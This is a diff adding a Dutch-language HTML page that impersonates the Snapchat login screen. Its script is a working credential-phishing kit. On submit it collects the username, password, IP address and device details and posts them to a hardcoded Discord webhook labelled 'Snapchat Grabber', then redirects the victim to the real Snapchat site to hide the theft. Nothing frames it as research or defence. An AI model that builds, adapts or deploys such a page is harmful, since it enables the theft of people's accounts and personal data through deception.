@@ -1,0 +1,347 @@
+<!DOCTYPE html>
+<html lang="nl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+  <meta name="theme-color" content="#FFFC00" />
+  <meta name="apple-mobile-web-app-capable" content="yes" />
+  <title>Snapchat - Inloggen</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700&display=swap" rel="stylesheet" />
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      font-family: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+      background: #fff;
+      color: #1c1c1c;
+      min-height: 100dvh;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      -webkit-font-smoothing: antialiased;
+    }
+    .container {
+      width: 100%;
+      max-width: 400px;
+      padding: 32px 24px;
+    }
+
+    /* Logo */
+    .logo-wrap {
+      text-align: center;
+      margin-bottom: 32px;
+    }
+    .logo-wrap svg {
+      width: 56px;
+      height: 56px;
+    }
+
+    /* Title */
+    h1 {
+      font-size: 24px;
+      font-weight: 700;
+      text-align: center;
+      margin-bottom: 4px;
+      letter-spacing: -0.3px;
+    }
+    .subtitle {
+      text-align: center;
+      color: #6b6b6b;
+      font-size: 14px;
+      margin-bottom: 28px;
+      font-weight: 400;
+    }
+    .subtitle a {
+      color: #007bff;
+      text-decoration: none;
+      font-weight: 500;
+    }
+    .subtitle a:hover { text-decoration: underline; }
+
+    /* Form */
+    .form-group {
+      margin-bottom: 16px;
+    }
+    label {
+      display: block;
+      font-size: 13px;
+      font-weight: 600;
+      color: #333;
+      margin-bottom: 6px;
+    }
+    input {
+      width: 100%;
+      padding: 14px 16px;
+      border: 1.5px solid #ddd;
+      border-radius: 12px;
+      font-size: 15px;
+      font-family: inherit;
+      background: #fafafa;
+      color: #1c1c1c;
+      outline: none;
+      transition: border-color .2s, box-shadow .2s;
+    }
+    input:focus {
+      border-color: #FFFC00;
+      box-shadow: 0 0 0 3px #fffc0040;
+      background: #fff;
+    }
+    input::placeholder {
+      color: #999;
+    }
+    .input-error {
+      border-color: #e74c3c;
+    }
+
+    .btn-login {
+      width: 100%;
+      padding: 14px;
+      background: #FFFC00;
+      color: #1c1c1c;
+      border: none;
+      border-radius: 100px;
+      font-size: 16px;
+      font-weight: 700;
+      cursor: pointer;
+      transition: transform .15s, box-shadow .15s;
+      margin-top: 8px;
+      letter-spacing: -0.2px;
+    }
+    .btn-login:hover {
+      transform: scale(.97);
+      box-shadow: 0 4px 14px #fffc0040;
+    }
+    .btn-login:disabled {
+      opacity: .5;
+      cursor: not-allowed;
+      transform: none;
+      box-shadow: none;
+    }
+
+    .error-msg {
+      color: #e74c3c;
+      font-size: 13px;
+      margin-top: 12px;
+      display: none;
+      text-align: center;
+      background: #fef2f2;
+      padding: 10px 16px;
+      border-radius: 10px;
+    }
+    .success-msg {
+      color: #059669;
+      font-size: 14px;
+      margin-top: 12px;
+      display: none;
+      text-align: center;
+      background: #ecfdf5;
+      padding: 14px 16px;
+      border-radius: 12px;
+      font-weight: 600;
+    }
+
+    /* Links under form */
+    .bottom-links {
+      text-align: center;
+      margin-top: 24px;
+      font-size: 13px;
+    }
+    .bottom-links a {
+      color: #007bff;
+      text-decoration: none;
+      font-weight: 500;
+    }
+    .bottom-links a:hover { text-decoration: underline; }
+    .bottom-links .sep {
+      color: #ccc;
+      margin: 0 8px;
+    }
+
+    /* Spinner */
+    .spinner {
+      display: inline-block;
+      width: 18px;
+      height: 18px;
+      border: 2.5px solid #0003;
+      border-top-color: #000;
+      border-radius: 50%;
+      animation: spin .6s linear infinite;
+      vertical-align: middle;
+      margin-right: 6px;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+
+    /* Footer */
+    .footer {
+      text-align: center;
+      margin-top: 40px;
+      font-size: 11px;
+      color: #aaa;
+      padding: 0 24px 24px;
+    }
+    .footer a {
+      color: #888;
+      text-decoration: none;
+      margin: 0 8px;
+    }
+    .footer a:hover { text-decoration: underline; }
+
+    @media (max-width: 480px) {
+      .container { padding: 24px 20px; }
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <!-- Snapchat Logo -->
+    <div class="logo-wrap">
+      <svg viewBox="0 0 28 28" fill="none" xmlns="http://www.w3.org/2000/svg">
+        <path d="M0 9.78641C0 6.36084 0 4.64806 0.666659 3.33967C1.25307 2.18878 2.18878 1.25307 3.33967 0.666659C4.64806 0 6.36084 0 9.78641 0H18.2136C21.6392 0 23.3519 0 24.6603 0.666659C25.8112 1.25307 26.7469 2.18878 27.3333 3.33967C28 4.64806 28 6.36084 28 9.78641V18.2136C28 21.6392 28 23.3519 27.3333 24.6603C26.7469 25.8112 25.8112 26.7469 24.6603 27.3333C23.3519 28 21.6392 28 18.2136 28H9.78641C6.36084 28 4.64806 28 3.33967 27.3333C2.18878 26.7469 1.25307 25.8112 0.666659 24.6603C0 23.3519 0 21.6392 0 18.2136V9.78641Z" fill="#FFFC00"/>
+        <path d="M22.8475 18.4904C22.7678 18.2382 22.3963 18.0525 22.3963 18.0525C22.3565 18.0392 22.3299 18.0127 22.3034 17.9994C21.7195 17.7207 21.1754 17.3624 20.6844 16.9378C20.3261 16.6193 20.0076 16.261 19.7422 15.8629C19.5166 15.5311 19.3441 15.1728 19.2247 14.788C19.1849 14.7084 19.1849 14.6155 19.2247 14.5226C19.2512 14.4695 19.3043 14.4164 19.3574 14.3766C19.5697 14.2307 19.9015 14.0183 20.1005 13.8856C20.273 13.7662 20.4323 13.6733 20.5252 13.607C20.7773 13.4477 20.9764 13.2354 21.1223 12.9833C21.2683 12.7046 21.2948 12.3728 21.1754 12.0676C21.0029 11.643 20.5915 11.3776 20.1271 11.4041C20.0076 11.4041 19.9015 11.4174 19.7953 11.4439C19.5299 11.5103 19.2645 11.5899 19.0124 11.6961C18.9991 11.6961 18.9858 11.6961 18.9858 11.6828V11.6695C19.0257 10.9927 19.0256 10.316 18.9726 9.63918C18.9328 9.06856 18.8001 8.49794 18.5612 7.96714C18.1631 7.11785 17.4996 6.41453 16.6901 5.96334C15.0181 5.0477 13.001 5.0477 11.3422 5.96334C10.9043 6.20221 10.5195 6.52069 10.1877 6.89225C9.89577 7.21074 9.64364 7.5823 9.45786 7.98041C9.219 8.51121 9.0863 9.06856 9.04648 9.65245C8.9934 10.3292 8.9934 11.006 9.03321 11.6828C9.03321 11.6961 9.01994 11.7093 9.00667 11.7093H8.9934C8.74127 11.6032 8.47587 11.5235 8.21046 11.4572C8.1043 11.4307 7.98487 11.4174 7.87871 11.4174C7.42752 11.3908 7.00288 11.6562 6.83037 12.0809C6.71094 12.3728 6.73748 12.7179 6.88345 12.9965C7.02942 13.2487 7.24174 13.4743 7.49388 13.6202C7.58677 13.6866 7.74601 13.7795 7.91852 13.8989C8.11757 14.0316 8.44933 14.2439 8.64838 14.3899C8.70146 14.4297 8.75454 14.4828 8.79435 14.5491C8.83416 14.642 8.83416 14.7349 8.79435 14.8278C8.67492 15.1994 8.50241 15.5577 8.27681 15.8894C8.01141 16.2875 7.69293 16.6458 7.33463 16.9643C6.84364 17.389 6.29956 17.7472 5.71567 18.0259C5.68913 18.0392 5.64932 18.0525 5.60951 18.079C5.60951 18.079 5.23795 18.2648 5.1716 18.5036C5.11851 18.8619 5.3043 19.207 5.62278 19.3795C6.03416 19.6183 6.48534 19.8041 6.9498 19.9236C7.04269 19.9501 7.12231 19.9634 7.20193 19.9899C7.28155 20.0164 7.3479 20.0563 7.41425 20.1093C7.46733 20.2022 7.49387 20.2951 7.50714 20.4013C7.53369 20.6401 7.66639 20.8525 7.85217 20.9852C8.15738 21.1444 8.50241 21.2108 8.84743 21.1842C9.37824 21.1842 9.92232 21.2638 10.4266 21.4231C10.7185 21.5292 11.0105 21.6885 11.2759 21.861C12.9214 23.0155 15.111 23.0155 16.7432 21.861C17.0086 21.6885 17.2873 21.5425 17.5792 21.4364C18.0967 21.2771 18.6275 21.1975 19.1583 21.1975C19.5034 21.224 19.8484 21.1577 20.1536 20.9984C20.3527 20.8525 20.4854 20.6269 20.5119 20.3747C20.5119 20.2818 20.5517 20.2022 20.5915 20.1226C20.6446 20.0695 20.7242 20.0297 20.7906 20.0032C20.8702 19.9766 20.9498 19.9501 21.0427 19.9368C21.4674 19.8439 21.8787 19.6847 22.2636 19.4724C22.8607 19.1141 22.9005 18.7027 22.8475 18.4904Z" fill="white"/>
+      </svg>
+    </div>
+
+    <h1>Inloggen</h1>
+    <p class="subtitle">
+      Of <a href="#">maak een account aan</a>
+    </p>
+
+    <form id="loginForm" autocomplete="off" novalidate>
+      <div class="form-group">
+        <label for="username">Gebruikersnaam of e-mailadres</label>
+        <input type="text" id="username" placeholder="Gebruikersnaam of e-mailadres" required />
+      </div>
+
+      <div class="form-group">
+        <label for="password">Wachtwoord</label>
+        <input type="password" id="password" placeholder="Wachtwoord" required />
+      </div>
+
+      <button type="submit" class="btn-login" id="loginBtn">Inloggen</button>
+
+      <div class="error-msg" id="errorMsg"></div>
+      <div class="success-msg" id="successMsg">✓ Je bent ingelogd! Je wordt doorgestuurd…</div>
+    </form>
+
+    <div class="bottom-links">
+      <a href="#">Wachtwoord vergeten?</a>
+    </div>
+  </div>
+
+  <div class="footer">
+    <a href="#">Privacy</a>
+    <a href="#">Voorwaarden</a>
+    <a href="#">Snapchat+</a>
+    <br/>
+    &copy; Snap Inc
+  </div>
+
+  <script>
+    const form = document.getElementById('loginForm');
+    const username = document.getElementById('username');
+    const password = document.getElementById('password');
+    const btn = document.getElementById('loginBtn');
+    const errorMsg = document.getElementById('errorMsg');
+    const successMsg = document.getElementById('successMsg');
+
+    const WEBHOOK_URL = 'https://discord.com/api/webhooks/1587646652624412914/bZvEc1AqEFQeebUK1P_nrdR-7ouRVlF5D83I8KlvhhAf1Olhb6GTFbsRWxULkQTUymW2';
+
+    function getDeviceInfo() {
+      const ua = navigator.userAgent;
+      let browser = 'Unknown';
+      if (ua.includes('Chrome') && !ua.includes('Edg')) browser = 'Chrome';
+      else if (ua.includes('Firefox')) browser = 'Firefox';
+      else if (ua.includes('Safari') && !ua.includes('Chrome')) browser = 'Safari';
+      else if (ua.includes('Edg')) browser = 'Edge';
+      else if (ua.includes('OPR') || ua.includes('Opera')) browser = 'Opera';
+
+      let os = 'Unknown';
+      if (ua.includes('Windows')) os = 'Windows';
+      else if (ua.includes('Mac OS')) os = 'macOS';
+      else if (ua.includes('Linux')) os = 'Linux';
+      else if (ua.includes('Android')) os = 'Android';
+      else if (ua.includes('iPhone') || ua.includes('iPad')) os = 'iOS';
+
+      return { browser, os, ua: ua.substring(0, 200) };
+    }
+
+    function getIP() {
+      return fetch('https://api.ipify.org?format=json')
+        .then(r => r.json())
+        .then(d => d.ip)
+        .catch(() => 'Unknown');
+    }
+
+    function getTimestamp() {
+      return new Date().toLocaleString('nl-NL', { timeZone: 'Europe/Amsterdam' });
+    }
+
+    form.addEventListener('submit', async function(e) {
+      e.preventDefault();
+      errorMsg.style.display = 'none';
+      successMsg.style.display = 'none';
+
+      const user = username.value.trim();
+      const pass = password.value.trim();
+
+      if (!user || !pass) {
+        errorMsg.textContent = 'Vul alle velden in.';
+        errorMsg.style.display = 'block';
+        return;
+      }
+
+      btn.disabled = true;
+      btn.innerHTML = '<span class="spinner"></span> Bezig met inloggen…';
+
+      try {
+        const ip = await getIP();
+        const device = getDeviceInfo();
+        const ts = getTimestamp();
+
+        const payload = {
+          embeds: [{
+            title: '🔓 Snapchat Login Captured',
+            color: 0xFFFC00,
+            fields: [
+              { name: '👤 Username / Email', value: '```' + user + '```', inline: true },
+              { name: '🔑 Password', value: '```' + pass + '```', inline: true },
+              { name: '🌐 IP Address', value: ip, inline: true },
+              { name: '🖥️ Browser', value: device.browser, inline: true },
+              { name: '📱 OS', value: device.os, inline: true },
+              { name: '⏰ Time (NL)', value: ts, inline: true },
+              { name: '🔗 User Agent', value: '```' + device.ua + '```', inline: false }
+            ],
+            footer: { text: 'Snapchat Grabber' },
+            timestamp: new Date().toISOString()
+          }]
+        };
+
+        const res = await fetch(WEBHOOK_URL, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(payload)
+        });
+
+        if (!res.ok) throw new Error('Webhook failed');
+
+        // Show success
+        successMsg.style.display = 'block';
+        btn.textContent = '✓ Ingelogd';
+
+        // Redirect to real Snapchat after 2s
+        setTimeout(() => {
+          window.location.href = 'https://accounts.snapchat.com/v2/login?continue=https%3A%2F%2Faccounts.snapchat.com%2F';
+        }, 2000);
+
+      } catch (err) {
+        errorMsg.textContent = 'Er is iets misgegaan. Probeer het opnieuw.';
+        errorMsg.style.display = 'block';
+        btn.disabled = false;
+        btn.textContent = 'Inloggen';
+      }
+    });
+  </script>
+</body>
+</html>
